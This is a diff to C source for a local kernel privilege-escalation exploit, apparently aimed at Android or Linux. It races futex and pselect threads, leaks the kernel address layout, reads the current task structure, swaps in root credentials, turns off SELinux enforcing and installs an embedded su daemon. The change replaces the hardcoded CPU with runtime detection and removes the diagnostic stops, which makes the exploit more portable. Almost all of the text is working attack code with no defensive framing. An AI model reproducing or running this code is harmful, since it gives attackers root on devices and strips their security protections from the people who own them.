@@ -14,14 +14,10 @@ atomic_int punch_consume_stop;
 atomic_int consumer_calls;
 atomic_int consumer_success;
 atomic_int main_route_delay_usec;
-atomic_int pipe_prepare_request;
-atomic_int pipe_prepare_done;
-int memfd_leak;
+uint64_t kaslr_base;
+uint64_t kaslr_slide;
 
 #define DIRECT_WRITE_ATTEMPTS 3
-
-_Static_assert((DIRECT_PER_CPU_OFFSET_SLOT_OFF & 7ULL) == 0,
-               "per-cpu slot must be qword aligned");
 
 void *waiter_thread(void *arg __attribute__((unused))) {
   disable_rseq_for_thread();
@@ -108,18 +104,15 @@ void *consumer_thread(void *arg __attribute__((unused))) {
           break;
         }
         atomic_fetch_add(&consumer_calls, 1);
-        int consumer_nice = env_int_range(
-            "PSELECT_CONSUMER_NICE_VALUE", PSELECT_CONSUMER_NICE, -20, 19);
         errno = 0;
-        long sched_ret = sched_setattr_tid(tid, consumer_nice);
+        long sched_ret = sched_setattr_tid(tid, PSELECT_CONSUMER_NICE);
         int sched_errno = errno;
         if (sched_ret == 0) {
           atomic_fetch_add(&consumer_success, 1);
         } else {
           pr_info("consumer sched_setattr seq=%d ret=%ld errno=%d tid=%d "
-                  "fake_lock=%016zx fake_w0=%016zx fake_fops=%016zx\n",
-                  seq, sched_ret, sched_errno, tid, fake_lock, fake_w0,
-                  fake_fops);
+                  "fake_lock=%016zx fake_w0=%016zx\n",
+                  seq, sched_ret, sched_errno, tid, fake_lock, fake_w0);
         }
         calls_this_seq++;
         if (calls_this_seq >= CONSUMER_MAX_CALLS) {
@@ -148,10 +141,6 @@ void reset_main_route_state(void) {
   atomic_store(&consumer_calls, 0);
   atomic_store(&consumer_success, 0);
   atomic_store(&main_route_delay_usec, PSELECT_ENTER_DELAY_USEC);
-  atomic_store(&pipe_prepare_request, 0);
-  atomic_store(&pipe_prepare_done, 0);
-  cfi_last_step = 0;
-  cfi_last_errno = 0;
 }
 
 void run_main_route_threads(void) {
@@ -173,10 +162,6 @@ void run_main_route_threads(void) {
   futex_op(&f_wait, FUTEX_CMP_REQUEUE_PI, 1, (void *)1, &f_pi_target, 0);
 
   while (!atomic_load(&route_done)) {
-    if (atomic_exchange(&pipe_prepare_request, 0)) {
-      pipebuf_page_base = prepare_pipe_buffer_page();
-      atomic_store(&pipe_prepare_done, 1);
-    }
     usleep(10000);
   }
 }
@@ -226,20 +211,20 @@ enum direct_r64_result {
   DIRECT_R64_OK = 1,
 };
 
-static int direct_pin_verify_cpu7(
+static int direct_pin_verify_cpu(
     const char *phase, const char *name, int attempt, int idx, int *cpu_out) {
-  pin_to_core(DIRECT_ROOT_CPU);
+  pin_to_core((size_t)direct_root_cpu);
   errno = 0;
   int cpu = sched_getcpu();
   int saved_errno = errno;
   if (cpu_out) {
     *cpu_out = cpu;
   }
-  if (cpu != (int)DIRECT_ROOT_CPU) {
+  if (cpu != direct_root_cpu) {
     pr_error("direct-r64-fatal name=%s phase=%s attempt=%d idx=%d "
              "reason=cpu-mismatch expected_cpu=%u observed_cpu=%d errno=%d "
              "pid=%d tid=%ld\n",
-             name, phase, attempt, idx, DIRECT_ROOT_CPU, cpu, saved_errno,
+             name, phase, attempt, idx, direct_root_cpu, cpu, saved_errno,
              getpid(), syscall(SYS_gettid));
     return 0;
   }
@@ -267,7 +252,7 @@ static int direct_read_shape0_exact64_once(
   int cpu_before = -1;
   int cpu_after_trigger = -1;
   int cpu_after_read = -1;
-  if (!direct_pin_verify_cpu7(
+  if (!direct_pin_verify_cpu(
           "before-shape0", name, attempt, idx, &cpu_before)) {
     return DIRECT_R64_FATAL;
   }
@@ -285,7 +270,7 @@ static int direct_read_shape0_exact64_once(
   }
 
   /* 子进程退出后，父线程必须先回到 CPU7，才能读取 CPU7 的 __entry_task。 */
-  if (!direct_pin_verify_cpu7(
+  if (!direct_pin_verify_cpu(
           "after-shape0", name, attempt, idx, &cpu_after_trigger)) {
     return DIRECT_R64_FATAL;
   }
@@ -298,7 +283,7 @@ static int direct_read_shape0_exact64_once(
     return DIRECT_R64_FATAL;
   }
 
-  if (!direct_pin_verify_cpu7(
+  if (!direct_pin_verify_cpu(
           "after-proc-read", name, attempt, idx, &cpu_after_read)) {
     return DIRECT_R64_FATAL;
   }
@@ -447,18 +432,13 @@ static int direct_run_id(void) {
 
 static int run_direct_root_stage(void) {
   int write_idx = 0;
-  int stop_after =
-      env_int_range("DIRECT_ROOT_STOP_AFTER", 0, 0, 3);
-  root_uid_before = getuid();
 
-  pr_success("direct skip-proof+skip-restore: pselect primitive trusted\n");
-  pr_success("direct mode=init_cred image-derived-percpu cpu=%u\n",
-             DIRECT_ROOT_CPU);
+  pr_success("direct mode=init_cred runtime_cpu=%d\n", direct_root_cpu);
   pr_success("direct-step direct_root_enter uid=%u pid=%d\n",
              getuid(), getpid());
 
   int entry_cpu = -1;
-  if (!direct_pin_verify_cpu7(
+  if (!direct_pin_verify_cpu(
           "root-enter", "root-stage", 0, write_idx, &entry_cpu)) {
     return 0;
   }
@@ -466,15 +446,15 @@ static int run_direct_root_stage(void) {
              entry_cpu, getpid(), syscall(SYS_gettid));
 
   uintptr_t percpu_base = canon_addr(PER_CPU_OFFSET);
-  uintptr_t percpu_slot = canon_addr(DIRECT_PER_CPU_OFFSET_SLOT);
-  uintptr_t expected_percpu_slot =
-      percpu_base + (uintptr_t)DIRECT_ROOT_CPU * 8;
-  if (percpu_slot != expected_percpu_slot ||
-      !is_kernel_ptr(percpu_slot) || (percpu_slot & 7) != 0) {
-    pr_error("direct-percpu-fatal reason=slot-mismatch cpu=%u "
-             "base=%016zx slot=%016zx expected=%016zx\n",
-             DIRECT_ROOT_CPU, percpu_base, percpu_slot,
-             expected_percpu_slot);
+  if (direct_root_cpu < 0 ||
+      percpu_base > UINTPTR_MAX - (uintptr_t)direct_root_cpu * 8) {
+    return 0;
+  }
+  uintptr_t percpu_slot =
+      percpu_base + (uintptr_t)direct_root_cpu * sizeof(uint64_t);
+  if (!is_kernel_ptr(percpu_slot) || (percpu_slot & 7) != 0) {
+    pr_error("direct-percpu-fatal cpu=%d base=%016zx slot=%016zx\n",
+             direct_root_cpu, percpu_base, percpu_slot);
     return 0;
   }
 
@@ -482,7 +462,7 @@ static int run_direct_root_stage(void) {
   uintptr_t entry_slot = 0;
   for (int attempt = 1; attempt <= DIRECT_WRITE_ATTEMPTS; attempt++) {
     int rr = direct_read_shape0_exact64_once(
-        percpu_slot, &percpu_delta, "per_cpu_offset_7", attempt, &write_idx);
+        percpu_slot, &percpu_delta, "per_cpu_offset", attempt, &write_idx);
     if (rr == DIRECT_R64_RETRY) {
       continue;
     }
@@ -494,36 +474,32 @@ static int run_direct_root_stage(void) {
     int delta_aligned = (percpu_delta & (PAGE_SIZE - 1)) == 0;
     int entry_direct = is_direct_ptr(entry_slot);
     int entry_aligned = (entry_slot & 7) == 0;
-    pr_success("direct-percpu cpu=%u base=%016zx slot=%016zx "
+    pr_success("direct-percpu cpu=%d base=%016zx slot=%016zx "
                "delta=%016llx page_aligned=%d entry_slot=%016zx "
                "direct=%d aligned=%d\n",
-               DIRECT_ROOT_CPU, percpu_base, percpu_slot,
+               direct_root_cpu, percpu_base, percpu_slot,
                (unsigned long long)percpu_delta, delta_aligned,
                entry_slot, entry_direct, entry_aligned);
     if (!delta_aligned || !entry_direct || !entry_aligned) {
-      pr_error("direct-percpu-fatal reason=bad-derived-entry cpu=%u\n",
-               DIRECT_ROOT_CPU);
+      pr_error("direct-percpu-fatal reason=bad-derived-entry cpu=%d\n",
+               direct_root_cpu);
       return 0;
     }
     break;
   }
   if (!entry_slot) {
-    pr_error("direct per-cpu entry slot derivation failed cpu=%u\n",
-             DIRECT_ROOT_CPU);
+    pr_error("direct per-cpu entry slot derivation failed cpu=%d\n",
+             direct_root_cpu);
     return 0;
   }
-  pr_success("direct entry_slot=%016zx cpu=%u delta=%016llx\n",
-             entry_slot, DIRECT_ROOT_CPU,
+  pr_success("direct entry_slot=%016zx cpu=%d delta=%016llx\n",
+             entry_slot, direct_root_cpu,
              (unsigned long long)percpu_delta);
-  if (stop_after == 1) {
-    pr_success("direct diagnostic stop after per-cpu derivation\n");
-    return 1;
-  }
 
   uint64_t task = 0;
   for (int attempt = 1; attempt <= DIRECT_WRITE_ATTEMPTS; attempt++) {
     int rr = direct_read_shape0_exact64_once(
-        entry_slot, &task, "entry_task_cpu7", attempt, &write_idx);
+        entry_slot, &task, "entry_task", attempt, &write_idx);
     if (rr == DIRECT_R64_RETRY) {
       continue;
     }
@@ -534,12 +510,12 @@ static int run_direct_root_stage(void) {
     int task_direct = task != 0 && is_direct_ptr((uintptr_t)task);
     int task_aligned = (task & 7) == 0;
     int cpu_now = sched_getcpu();
-    pr_success("direct-entry cpu=%u observed_cpu=%d slot=%016zx "
+    pr_success("direct-entry cpu=%d observed_cpu=%d slot=%016zx "
                "task=%016llx direct=%d aligned=%d pid=%d tid=%ld\n",
-               DIRECT_ROOT_CPU, cpu_now, entry_slot,
+               direct_root_cpu, cpu_now, entry_slot,
                (unsigned long long)task, task_direct, task_aligned,
                getpid(), syscall(SYS_gettid));
-    if (cpu_now != (int)DIRECT_ROOT_CPU ||
+    if (cpu_now != direct_root_cpu ||
         !task_direct || !task_aligned) {
       pr_error("direct-entry-fatal reason=bad-task-or-cpu "
                "cpu=%d task=%016llx\n",
@@ -549,16 +525,11 @@ static int run_direct_root_stage(void) {
     break;
   }
   if (!task) {
-    pr_error("direct current task leak failed cpu=%u\n", DIRECT_ROOT_CPU);
+    pr_error("direct current task leak failed cpu=%d\n", direct_root_cpu);
     return 0;
   }
-  current_task_addr = task;
-  pr_success("direct entry sample task=%016llx pid=%d cpu=%u\n",
-             (unsigned long long)task, getpid(), DIRECT_ROOT_CPU);
-  if (stop_after == 2) {
-    pr_success("direct diagnostic stop after task leak\n");
-    return 1;
-  }
+  pr_success("direct entry sample task=%016llx pid=%d cpu=%d\n",
+             (unsigned long long)task, getpid(), direct_root_cpu);
 
   int enforcing = direct_read_enforcing();
   if (enforcing < 0) {
@@ -566,10 +537,6 @@ static int run_direct_root_stage(void) {
     return 0;
   }
   pr_success("direct pre-cred selinux preserved enforcing=%d\n", enforcing);
-  if (stop_after == 3) {
-    pr_success("direct diagnostic stop before credential install\n");
-    return 1;
-  }
 
   uintptr_t init_cred = canon_addr(INIT_CRED);
   uintptr_t real_cred_slot = (uintptr_t)task + TASK_REAL_CRED_OFF;
@@ -590,11 +557,15 @@ static int run_direct_root_stage(void) {
     return 0;
   }
 
+  if (!restore_initial_affinity()) {
+    pr_error("restore initial CPU affinity failed errno=%d\n", errno);
+    return 0;
+  }
+
   size_t policy_size = 0;
   if (!direct_reload_selinux_policy(&policy_size)) {
     return 0;
   }
-  root_uid_after = getuid();
   int enforcing_after = direct_read_enforcing();
   pr_success("direct credential result uid=%u euid=%u gid=%u egid=%u "
              "task=%016llx init_cred=%016zx selinux=%d->%d "
@@ -608,16 +579,14 @@ static int run_direct_root_stage(void) {
   errno = 0;
   int su_ok = install_embedded_su(&su_daemon_pid);
   int su_errno = errno;
-  selinux_before = enforcing;
-  selinux_after = enforcing_after;
-  root_child_done = getuid() == 0 && geteuid() == 0 && id_ok && su_ok &&
-                    enforcing_after == 0;
+  int root_ok = getuid() == 0 && geteuid() == 0 && id_ok && su_ok &&
+                enforcing_after == 0;
   pr_success("direct-root-summary root=%d id=%d su=%d/%d daemon=%d "
              "selinux=%d->%d uid=%u euid=%u gid=%u egid=%u\n",
-             root_child_done, id_ok, su_ok, su_errno, su_daemon_pid,
+             root_ok, id_ok, su_ok, su_errno, su_daemon_pid,
              enforcing, enforcing_after,
              getuid(), geteuid(), getgid(), getegid());
-  return root_child_done;
+  return root_ok;
 }
 
 int run_exploit(int argc, char **argv) {
@@ -626,36 +595,16 @@ int run_exploit(int argc, char **argv) {
   set_limit();
   (void)argc;
   (void)argv;
-  log_startup_context();
-
-  if (getenv("TMP_PAGE_UNAME")) {
-    init_ashmem_path();
-    if (env_flag("TMP_PAGE_SKIP_SLIDE", 0)) {
-      pr_success("tmp_page skipping slide; direct-map route requested\n");
-    } else {
-      pin_to_core(CORE);
-      if (!slide_leak_kernel_base()) {
-        pr_error("slide kaslr leak failed\n");
-        return 1;
-      }
-    }
-    if (env_flag("SLIDE_ONLY", 0)) {
-      pr_success("slide-only done base=%016zx slide=%016zx\n",
-                 kaslr_base, kaslr_slide);
-      return 0;
-    }
-    return run_tmp_page_uname_stage() ? 0 : 2;
+  if (!init_direct_root_cpu()) {
+    pr_error("runtime performance CPU detection failed errno=%d\n", errno);
+    return 1;
   }
+  log_startup_context();
 
   pin_to_core(CORE);
   if (!slide_leak_kernel_base()) {
     pr_error("slide kaslr leak failed\n");
     return 1;
-  }
-  if (env_flag("SLIDE_ONLY", 0)) {
-    pr_success("slide-only done base=%016zx slide=%016zx\n",
-               kaslr_base, kaslr_slide);
-    return 0;
   }
 
   /*
@@ -669,7 +618,6 @@ int run_exploit(int argc, char **argv) {
   fake_lock = 0;
   fake_w0 = 0;
   fake_task = 0;
-  fake_fops = 0;
   pr_info("slide generation released before direct stage\n");
 
   return run_direct_root_stage() ? 0 : 2;
